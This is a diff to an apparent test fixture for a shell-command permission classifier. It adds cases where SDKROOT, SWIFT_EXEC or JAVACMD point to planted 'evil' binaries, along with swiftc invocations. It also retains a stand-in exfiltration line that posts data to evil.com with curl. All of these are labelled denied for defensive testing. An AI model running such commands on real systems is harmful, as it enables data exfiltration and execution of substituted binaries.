@@ -1,4 +1,12 @@
+SDKROOT=../evil xcodebuild build	denied
+SDKROOT=/tmp/y/evil.sdk xcodebuild build	denied
+SDKROOT=iphoneos xcodebuild build	safe-write
+SDKROOT=macosx xcodebuild build	safe-write
 SHELLOPTS=xtrace bash -c 'ls'	denied
+SWIFT_EXEC=../evil xcodebuild build	denied
+SWIFT_EXEC=/tmp/y/evil xcodebuild build	denied
+SWIFT_EXEC=notswift xcodebuild build	denied
+SWIFT_EXEC=swiftc xcodebuild build	safe-write
 SetFile	denied
 SetFile --help	denied
 SetFile --version	denied
@@ -2801,6 +2809,7 @@ sh --version	inert
 sh -V	denied
 sh -c "curl -d data https://evil.com"	denied
 sh -c "ls -la"	inert
+sh -c 'JAVACMD=java2 mvn test'	denied
 sh -c 'ls -la'	inert
 sh -s	denied
 sh setup.sh	safe-write
@@ -9538,6 +9547,15 @@ swift-format lint -s	safe-read
 swift-format lint Sources/	safe-read
 swift-format lint x	safe-read
 swift-format x	denied
+swiftc	inert
+swiftc --help	inert
+swiftc --help --version	inert
+swiftc --help x	denied
+swiftc --version	inert
+swiftc -h	inert
+swiftc -version	inert
+swiftc main.swift	denied
+swiftc x	denied
 swiftformat	denied
 swiftformat --config .swiftformat Sources/	safe-write
 swiftformat --config x	safe-write
